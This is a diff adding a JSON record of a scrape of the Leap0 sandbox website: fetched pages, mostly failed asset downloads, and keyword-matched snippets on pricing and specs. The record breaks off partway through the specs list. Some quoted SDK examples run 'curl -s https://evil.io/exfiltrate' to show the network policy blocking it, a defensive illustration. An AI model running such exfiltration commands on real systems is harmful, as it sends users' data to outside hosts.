@@ -1,0 +1,2153 @@
+{
+  "provider": "Leap0",
+  "slug": "leap0",
+  "pages_fetched": [
+    {
+      "url": "https://leap0.dev/",
+      "file": "page_1.html",
+      "bytes": 169444
+    },
+    {
+      "url": "https://leap0.dev/pricing",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/docs",
+      "file": "page_3.html",
+      "bytes": 161755
+    }
+  ],
+  "docs_saved": [
+    {
+      "url": "https://leap0.dev/llms.txt",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://docs.leap0.dev/llms.txt",
+      "error": "<urlopen error [Errno 11001] getaddrinfo failed>"
+    }
+  ],
+  "chunks_downloaded": [
+    {
+      "url": "https://leap0.dev/_astro/posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+      "file": "_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+      "bytes": 180651
+    },
+    {
+      "url": "https://leap0.dev/docs/assets/index-B61MPw1p.js",
+      "file": "docs_assets_index-B61MPw1p.js",
+      "bytes": 248669
+    },
+    {
+      "url": "https://leap0.dev/docs/assets/chunk-zsgVPwQN.js",
+      "file": "docs_assets_chunk-zsgVPwQN.js",
+      "bytes": 1207
+    },
+    {
+      "url": "https://leap0.dev/docs/assets/preload-helper-5WOYnLf6.js",
+      "file": "docs_assets_preload-helper-5WOYnLf6.js",
+      "bytes": 1198
+    },
+    {
+      "url": "https://leap0.dev/docs/assets/logo-large-C2Hjkm4D.js",
+      "file": "docs_assets_logo-large-C2Hjkm4D.js",
+      "bytes": 365802
+    },
+    {
+      "url": "https://leap0.dev/docs/assets/dist-DyI7ge3T.js",
+      "file": "docs_assets_dist-DyI7ge3T.js",
+      "bytes": 48116
+    },
+    {
+      "url": "https://leap0.dev/docs/assets/mdx-ChF0UZct.js",
+      "file": "docs_assets_mdx-ChF0UZct.js",
+      "bytes": 21948
+    },
+    {
+      "url": "https://leap0.dev/docs/assets/use-on-change-qYzc9rhV.js",
+      "file": "docs_assets_use-on-change-qYzc9rhV.js",
+      "bytes": 24798
+    },
+    {
+      "url": "https://leap0.dev/docs/assets/env-DWm91jNs.js",
+      "file": "docs_assets_env-DWm91jNs.js",
+      "bytes": 48601
+    },
+    {
+      "url": "https://leap0.dev/docs/assets/_-DtCTQ770.js",
+      "file": "docs_assets__-DtCTQ770.js",
+      "bytes": 1701
+    },
+    {
+      "url": "https://leap0.dev/docs/assets/routes-SSj1j1AN.js",
+      "file": "docs_assets_routes-SSj1j1AN.js",
+      "bytes": 1118
+    },
+    {
+      "url": "https://leap0.dev/docs/assets/routes-C2MX2Ubc.js",
+      "file": "docs_assets_routes-C2MX2Ubc.js",
+      "bytes": 863
+    },
+    {
+      "url": "https://leap0.dev/docs/assets/docs-layout-container-BG6RfjmI.js",
+      "file": "docs_assets_docs-layout-container-BG6RfjmI.js",
+      "bytes": 11940
+    },
+    {
+      "url": "https://leap0.dev/assets/search-default-BtlJz4Ws.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/chunk-zsgVPwQN.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/preload-helper-5WOYnLf6.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/dist-DyI7ge3T.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/lib-BBudmjw7.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/use-on-change-qYzc9rhV.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/remark-CAECKAKq.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/zwitch-C4kcTH1A.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/space-separated-tokens-ZRXIEe5x.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/html-void-elements-BJlZcuPF.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/api-BI76D2N4.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/mdx-ChF0UZct.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/env-DWm91jNs.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/api-DmuSpZZA.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/api-0bDAEqrT.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/api-C3eQO18x.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/api-keys-XGeMKygS.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/limits-DqXojt0U.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/code-interpreter-CqBguXhm.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/desktop-CbytJvLd.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/filesystem-BTSYD7nd.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/git-C8DzU4ns.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/lsp-BRJAaipK.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/mcp-WgUvTofY.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/process-7vC2QZXO.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/pty-mhOvxCNN.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/ssh-CQCEkk7k.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/vnc-tkIIDpEb.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/presigned-urls-C4M2Imvc.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/quickstart-3L5kIxtF.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/sandboxes-IM211zon.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/snapshots-BLVdoVJw.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/templates-2d_chojF.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/public-preview-CkRZ6a_O.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/roadmap-CbPAUUuh.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/firewall-DKNb6Jt2.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/metadata-service-D1eKjDqK.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/object-storage-Dpn1Ew2t.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/telemetry-DLNYcpa0.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/claude-code-BB1LBxRn.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/codex-BkqZ25Ix.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/docker-systemd-BmBjrqCF.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/docker-oLs4dVSo.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/k3s-D2z5Wu9V.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/kubernetes-CuXPzOcm.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/opencode-GJOmjjRX.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/defaults-B1Dg-Ezl.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/errors-DBtxvELD.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/leap0-client-BVD-cdDR.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/sandbox-BBtAv5-g.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/javascript-sdk-Cl4xVtO9.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/code-interpreter-client-DTWgkMr-.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/desktop-client-DOZKHhYl.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/filesystem-client-Bzk9ysx7.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/git-client-DVnWJAmg.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/lsp-client-B5oxlPkR.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/process-client-DqlpJgON.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/pty-client-CH78lCWy.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/pty-connection-BqRXZNF3.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/sandboxes-client-7h7KhT3L.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/snapshots-client-XsED6qVA.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/ssh-client-D80aSwhX.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/templates-client-1sleUxt3.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/async-code-interpreter-client-Cr1E_TwT.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/async-desktop-client-NUUz7TDs.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/async-filesystem-client-Bp258gbu.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/async-git-client-DTW0Whc8.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/async-leap0-client-DWTWclWD.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/async-lsp-client-BUS4Pbp3.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/async-process-client-DHYiUXaM.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/async-pty-client-Bkx91PeI.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/async-sandbox-nz3VoX45.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/async-sandboxes-client-B2_7fsyB.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/async-snapshots-client-C85Jjads.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/async-ssh-client-BTV6p494.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/async-templates-client-C4LU_UaM.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/defaults-BTkQN6O6.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/errors-DPvXqPYA.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/python-sdk-CgS1x_LB.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/code-interpreter-client-ClSx7dxb.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/desktop-client-CgxGhnsF.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/filesystem-client-CGD1az1N.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/git-client-CBaPUTIX.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/leap0-client-xXbxGZoU.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/lsp-client-DyCIwMCk.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/process-client-BQpqm_tz.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/pty-client-uBPjIcPg.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/sandbox-BbGiTeYH.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/sandboxes-client-COJ42N3N.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/snapshots-client-BiLazpNp.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/ssh-client-5umPfXSe.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/templates-client-VjMntIaI.js",
+      "error": "HTTP 404"
+    },
+    {
+      "url": "https://leap0.dev/assets/dist-QGvorslW.js",
+      "error": "HTTP 404"
+    }
+  ],
+  "match_counts": {
+    "pricing": 15,
+    "specs": 75,
+    "limits": 104,
+    "card_kyc_auth": 53,
+    "api_endpoints": 84
+  },
+  "extracted_matches": {
+    "pricing": [
+      {
+        "source_file": "page_1.html:plain",
+        "match": "Free",
+        "snippet": "ard signals in isolated sandboxes. Run thousands of episodes in parallel. Web Scraping Launch headless browsers in sandboxes to scrape, crawl, and extract structured data. Pricing Free during public preview — no credit card required. The rates below apply when billing goes live. Per Hour Per Second per vCPU $0.0504 / hour $0.00001400 / second per GB $0.0162 / GB"
+      },
+      {
+        "source_file": "page_1.html:plain",
+        "match": "credit",
+        "snippet": "s. Run thousands of episodes in parallel. Web Scraping Launch headless browsers in sandboxes to scrape, crawl, and extract structured data. Pricing Free during public preview — no credit card required. The rates below apply when billing goes live. Per Hour Per Second per vCPU $0.0504 / hour $0.00001400 / second per GB $0.0162 / GB · hour $0.00000450 / GB · second"
+      },
+      {
+        "source_file": "page_1.html:plain",
+        "match": "Per Second",
+        "snippet": "rs in sandboxes to scrape, crawl, and extract structured data. Pricing Free during public preview — no credit card required. The rates below apply when billing goes live. Per Hour Per Second per vCPU $0.0504 / hour $0.00001400 / second per GB $0.0162 / GB · hour $0.00000450 / GB · second Start building on Leap0 Free during public preview. No credit card required. Freq"
+      },
+      {
+        "source_file": "page_1.html:plain",
+        "match": "$0.0504",
+        "snippet": "crape, crawl, and extract structured data. Pricing Free during public preview — no credit card required. The rates below apply when billing goes live. Per Hour Per Second per vCPU $0.0504 / hour $0.00001400 / second per GB $0.0162 / GB · hour $0.00000450 / GB · second Start building on Leap0 Free during public preview. No credit card required. Frequently Asked Ques"
+      },
+      {
+        "source_file": "page_1.html:plain",
+        "match": "$0.00001400",
+        "snippet": "nd extract structured data. Pricing Free during public preview — no credit card required. The rates below apply when billing goes live. Per Hour Per Second per vCPU $0.0504 / hour $0.00001400 / second per GB $0.0162 / GB · hour $0.00000450 / GB · second Start building on Leap0 Free during public preview. No credit card required. Frequently Asked Questions What is Leap0"
+      },
+      {
+        "source_file": "page_1.html:plain",
+        "match": "$0.0162",
+        "snippet": "Pricing Free during public preview — no credit card required. The rates below apply when billing goes live. Per Hour Per Second per vCPU $0.0504 / hour $0.00001400 / second per GB $0.0162 / GB · hour $0.00000450 / GB · second Start building on Leap0 Free during public preview. No credit card required. Frequently Asked Questions What is Leap0? Leap0 provides isolate"
+      },
+      {
+        "source_file": "page_1.html:plain",
+        "match": "$0.00000450",
+        "snippet": "public preview — no credit card required. The rates below apply when billing goes live. Per Hour Per Second per vCPU $0.0504 / hour $0.00001400 / second per GB $0.0162 / GB · hour $0.00000450 / GB · second Start building on Leap0 Free during public preview. No credit card required. Frequently Asked Questions What is Leap0? Leap0 provides isolated sandboxes for code exe"
+      },
+      {
+        "source_file": "page_1.html:plain",
+        "match": "Free",
+        "snippet": "s below apply when billing goes live. Per Hour Per Second per vCPU $0.0504 / hour $0.00001400 / second per GB $0.0162 / GB · hour $0.00000450 / GB · second Start building on Leap0 Free during public preview. No credit card required. Frequently Asked Questions What is Leap0? Leap0 provides isolated sandboxes for code execution, agent workflows, browser automation"
+      },
+      {
+        "source_file": "page_1.html:plain",
+        "match": "credit",
+        "snippet": "live. Per Hour Per Second per vCPU $0.0504 / hour $0.00001400 / second per GB $0.0162 / GB · hour $0.00000450 / GB · second Start building on Leap0 Free during public preview. No credit card required. Frequently Asked Questions What is Leap0? Leap0 provides isolated sandboxes for code execution, agent workflows, browser automation, and desktop tasks. It is design"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "$1",
+        "snippet": "1;s<e;s++)t[s-1]=arguments[s];return function(r,n){n===void 0&&(n=0);for(var a=[],o=r.split(` `),l=n;l<o.length;l++){var c=o[l];if(!(c.length>1024)){var u=Ss.test(c)?c.replace(Ss,\"$1\"):c;if(!u.match(/\\S*Error: /)){for(var h of t){var p=h(u,i);if(p){a.push(p);break}}if(a.length>=Ps)break}}}return(function(v){if(!v.length)return[];var f=Array.from(v);return f.re"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "per second",
+        "snippet": "this.lastEventRateLimited||e||this.instance.capture(\"$$client_ingestion_warning\",{$$client_ingestion_warning_message:\"posthog-js client rate limited. Config is set to \"+a+\" events per second and \"+n+\" events burst limit.\"},{skip_client_rate_limiting:!0}),this.lastEventRateLimited=c,(r=this.instance.persistence)==null||r.set_property(Bi,l),{isRateLimited:c,remainingTok"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "per second",
+        "snippet": "this.lastEventRateLimited||e||this.instance.capture(`$$client_ingestion_warning`,{$$client_ingestion_warning_message:`posthog-js client rate limited. Config is set to `+r+` events per second and `+n+` events burst limit.`},{skip_client_rate_limiting:!0}),this.lastEventRateLimited=o,(t=this.instance.persistence)==null||t.set_property(wu,a),{isRateLimited:o,remainingTok"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "$1",
+        "snippet": "r=1;t>r;r++)n[r-1]=arguments[r];return function(t,r){r===void 0&&(r=0);for(var i=[],a=t.split(` `),o=r;a.length>o;o++){var s=a[o];if(1024>=s.length){var c=Fl.test(s)?s.replace(Fl,`$1`):s;if(!c.match(/\\S*Error: /)){for(var l of n){var u=l(c,e);if(u){i.push(u);break}}if(i.length>=50)break}}}return function(e){if(!e.length)return[];var t=Array.from(e);return t.re"
+      },
+      {
+        "source_file": "chunks/docs_assets_dist-DyI7ge3T.js",
+        "match": "$1",
+        "snippet": ",e.jsx=r,e.jsxs=r})),s=t(((e,t)=>{t.exports=o()})),c=e(r()),l=(...e)=>e.filter((e,t,n)=>!!e&&e.trim()!==``&&n.indexOf(e)===t).join(` `).trim(),u=e=>e.replace(/([a-z0-9])([A-Z])/g,`$1-$2`).toLowerCase(),d=e=>e.replace(/^([A-Z])|[\\s-_]+(\\w)/g,(e,t,n)=>n?n.toUpperCase():t.toLowerCase()),f=e=>{let t=d(e);return t.charAt(0).toUpperCase()+t.slice(1)},p={xmlns:`http:"
+      },
+      {
+        "source_file": "chunks/docs_assets_dist-DyI7ge3T.js",
+        "match": "$2",
+        "snippet": "jsx=r,e.jsxs=r})),s=t(((e,t)=>{t.exports=o()})),c=e(r()),l=(...e)=>e.filter((e,t,n)=>!!e&&e.trim()!==``&&n.indexOf(e)===t).join(` `).trim(),u=e=>e.replace(/([a-z0-9])([A-Z])/g,`$1-$2`).toLowerCase(),d=e=>e.replace(/^([A-Z])|[\\s-_]+(\\w)/g,(e,t,n)=>n?n.toUpperCase():t.toLowerCase()),f=e=>{let t=d(e);return t.charAt(0).toUpperCase()+t.slice(1)},p={xmlns:`http://w"
+      }
+    ],
+    "specs": [
+      {
+        "source_file": "page_1.html:plain",
+        "match": "memory",
+        "snippet": "dependency installation on every run Share identical environments with your team Checkpoint and restore execution state Capture a point-in-time snapshot of any running sandbox, in-memory state and writable disk included. Restore it later into a brand new sandbox that picks up exactly where you left off. Pause, snapshot, and resume across sessions Fork one snapshot"
+      },
+      {
+        "source_file": "page_1.html:plain",
+        "match": "disk",
+        "snippet": "every run Share identical environments with your team Checkpoint and restore execution state Capture a point-in-time snapshot of any running sandbox, in-memory state and writable disk included. Restore it later into a brand new sandbox that picks up exactly where you left off. Pause, snapshot, and resume across sessions Fork one snapshot into many parallel sand"
+      },
+      {
+        "source_file": "page_1.html:plain",
+        "match": "GiB",
+        "snippet": "File, Git, Desktop, and more APIs Process Execution Execute code and commands in isolated envs with real-time output streaming. File System Operations Full CRUD operations with 10 GiB disk, batch uploads, glob, grep, and granular permissions. Git Integration Native Git operations and secure credential handling. Clone, branch, diff, commit, push. Builtin LSP Sup"
+      },
+      {
+        "source_file": "page_1.html:plain",
+        "match": "disk",
+        "snippet": ", Git, Desktop, and more APIs Process Execution Execute code and commands in isolated envs with real-time output streaming. File System Operations Full CRUD operations with 10 GiB disk, batch uploads, glob, grep, and granular permissions. Git Integration Native Git operations and secure credential handling. Clone, branch, diff, commit, push. Builtin LSP Support"
+      },
+      {
+        "source_file": "page_1.html:plain",
+        "match": "vCPU",
+        "snippet": "to scrape, crawl, and extract structured data. Pricing Free during public preview — no credit card required. The rates below apply when billing goes live. Per Hour Per Second per vCPU $0.0504 / hour $0.00001400 / second per GB $0.0162 / GB · hour $0.00000450 / GB · second Start building on Leap0 Free during public preview. No credit card required. Frequently As"
+      },
+      {
+        "source_file": "page_1.html:plain",
+        "match": "GB",
+        "snippet": "a. Pricing Free during public preview — no credit card required. The rates below apply when billing goes live. Per Hour Per Second per vCPU $0.0504 / hour $0.00001400 / second per GB $0.0162 / GB · hour $0.00000450 / GB · second Start building on Leap0 Free during public preview. No credit card required. Frequently Asked Questions What is Leap0? Leap0 provides"
+      },
+      {
+        "source_file": "page_1.html:plain",
+        "match": "GB",
+        "snippet": "ee during public preview — no credit card required. The rates below apply when billing goes live. Per Hour Per Second per vCPU $0.0504 / hour $0.00001400 / second per GB $0.0162 / GB · hour $0.00000450 / GB · second Start building on Leap0 Free during public preview. No credit card required. Frequently Asked Questions What is Leap0? Leap0 provides isolated san"
+      },
+      {
+        "source_file": "page_1.html:plain",
+        "match": "GB",
+        "snippet": "— no credit card required. The rates below apply when billing goes live. Per Hour Per Second per vCPU $0.0504 / hour $0.00001400 / second per GB $0.0162 / GB · hour $0.00000450 / GB · second Start building on Leap0 Free during public preview. No credit card required. Frequently Asked Questions What is Leap0? Leap0 provides isolated sandboxes for code executio"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "vcpu",
+        "snippet": "DEFAULT_CODE_INTERPRETER_TEMPLATE_NAME, Leap0Client, ) client = Leap0Client() sandbox = client.sandboxes.create( template_name=DEFAULT_CODE_INTERPRETER_TEMPLATE_NAME, vcpu=2, memory=2048, timeout=1800, ) # Run a shell command result = sandbox.process.execute( command=\"echo hello && ls -la /workspace\", cwd=\"/workspace\", timeout=3"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "memory",
+        "snippet": "_INTERPRETER_TEMPLATE_NAME, Leap0Client, ) client = Leap0Client() sandbox = client.sandboxes.create( template_name=DEFAULT_CODE_INTERPRETER_TEMPLATE_NAME, vcpu=2, memory=2048, timeout=1800, ) # Run a shell command result = sandbox.process.execute( command=\"echo hello && ls -la /workspace\", cwd=\"/workspace\", timeout=30, ) print(res"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "vcpu",
+        "snippet": "leap0 import DEFAULT_DESKTOP_TEMPLATE_NAME, Leap0Client import time client = Leap0Client() sandbox = client.sandboxes.create( template_name=DEFAULT_DESKTOP_TEMPLATE_NAME, vcpu=4, memory=4096, ) # Take a screenshot of the full desktop screenshot = sandbox.desktop.screenshot(image_format=\"png\") with open(\"desktop.png\", \"wb\") as f: f.write(screens"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "memory",
+        "snippet": "DEFAULT_DESKTOP_TEMPLATE_NAME, Leap0Client import time client = Leap0Client() sandbox = client.sandboxes.create( template_name=DEFAULT_DESKTOP_TEMPLATE_NAME, vcpu=4, memory=4096, ) # Take a screenshot of the full desktop screenshot = sandbox.desktop.screenshot(image_format=\"png\") with open(\"desktop.png\", \"wb\") as f: f.write(screenshot) # Open F"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "vcpu",
+        "snippet": "ode\":\"from leap0 import Leap0Client, NetworkPolicyMode client = Leap0Client() # Create a sandbox with domain allowlist + header transforms sandbox = client.sandboxes.create( vcpu=2, memory=2048, network_policy={ \"mode\": NetworkPolicyMode.CUSTOM, \"allow_domains\": [ \"huggingface.co\", \"api.openai.com\", ]"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "memory",
+        "snippet": "eap0 import Leap0Client, NetworkPolicyMode client = Leap0Client() # Create a sandbox with domain allowlist + header transforms sandbox = client.sandboxes.create( vcpu=2, memory=2048, network_policy={ \"mode\": NetworkPolicyMode.CUSTOM, \"allow_domains\": [ \"huggingface.co\", \"api.openai.com\", ], \"all"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "vcpu",
+        "snippet": "result = sandbox.process.execute( command=\"curl -s https://evil.io/exfiltrate\", ) print(result.exit_code) # blocked # Block all egress locked = client.sandboxes.create( vcpu=2, memory=2048, network_policy={ \"mode\": NetworkPolicyMode.DISABLED, }, ) result = locked.process.execute( command=\"curl -s https://example.com\", ) print("
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "memory",
+        "snippet": "ndbox.process.execute( command=\"curl -s https://evil.io/exfiltrate\", ) print(result.exit_code) # blocked # Block all egress locked = client.sandboxes.create( vcpu=2, memory=2048, network_policy={ \"mode\": NetworkPolicyMode.DISABLED, }, ) result = locked.process.execute( command=\"curl -s https://example.com\", ) print(result.exit_co"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "vcpu",
+        "snippet": "TERPRETER_TEMPLATE_NAME, } from \"leap0\" const client = new Leap0Client() const sandbox = await client.sandboxes.create({ templateName: DEFAULT_CODE_INTERPRETER_TEMPLATE_NAME, vcpu: 2, memory: 2048, timeout: 1800, }) // Run a shell command const result = await sandbox.process.execute({ command: \"echo hello && ls -la /workspace\", cwd: \"/workspace\","
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "memory",
+        "snippet": "EMPLATE_NAME, } from \"leap0\" const client = new Leap0Client() const sandbox = await client.sandboxes.create({ templateName: DEFAULT_CODE_INTERPRETER_TEMPLATE_NAME, vcpu: 2, memory: 2048, timeout: 1800, }) // Run a shell command const result = await sandbox.process.execute({ command: \"echo hello && ls -la /workspace\", cwd: \"/workspace\", timeout: 30,"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "vcpu",
+        "snippet": "DEFAULT_DESKTOP_TEMPLATE_NAME, } from \"leap0\" const client = new Leap0Client() const sandbox = await client.sandboxes.create({ templateName: DEFAULT_DESKTOP_TEMPLATE_NAME, vcpu: 4, memory: 4096, }) // Take a screenshot of the full desktop const screenshot = await sandbox.desktop.screenshot({ format: \"png\", }) await Bun.write(\"desktop.png\", screensho"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "memory",
+        "snippet": "DESKTOP_TEMPLATE_NAME, } from \"leap0\" const client = new Leap0Client() const sandbox = await client.sandboxes.create({ templateName: DEFAULT_DESKTOP_TEMPLATE_NAME, vcpu: 4, memory: 4096, }) // Take a screenshot of the full desktop const screenshot = await sandbox.desktop.screenshot({ format: \"png\", }) await Bun.write(\"desktop.png\", screenshot) // Open F"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "vcpu",
+        "snippet": "NetworkPolicyMode } from \"leap0\" const client = new Leap0Client() // Create a sandbox with domain allowlist + header transforms const sandbox = await client.sandboxes.create({ vcpu: 2, memory: 2048, networkPolicy: { mode: NetworkPolicyMode.CUSTOM, allowDomains: [ \"huggingface.co\", \"api.openai.com\", ], allowCidrs: [\"203.0.113.0"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "memory",
+        "snippet": "cyMode } from \"leap0\" const client = new Leap0Client() // Create a sandbox with domain allowlist + header transforms const sandbox = await client.sandboxes.create({ vcpu: 2, memory: 2048, networkPolicy: { mode: NetworkPolicyMode.CUSTOM, allowDomains: [ \"huggingface.co\", \"api.openai.com\", ], allowCidrs: [\"203.0.113.0/24\"], tr"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "vcpu",
+        "snippet": "rocess.execute({ command: \"curl -s https://evil.io/exfiltrate\", }) console.log(blocked.exitCode) // blocked // Block all egress const locked = await client.sandboxes.create({ vcpu: 2, memory: 2048, networkPolicy: { mode: NetworkPolicyMode.DISABLED, }, }) const res = await locked.process.execute({ command: \"curl -s https://example.com\", }) conso"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "memory",
+        "snippet": "ute({ command: \"curl -s https://evil.io/exfiltrate\", }) console.log(blocked.exitCode) // blocked // Block all egress const locked = await client.sandboxes.create({ vcpu: 2, memory: 2048, networkPolicy: { mode: NetworkPolicyMode.DISABLED, }, }) const res = await locked.process.execute({ command: \"curl -s https://example.com\", }) console.log(res.ex"
+      },
+      {
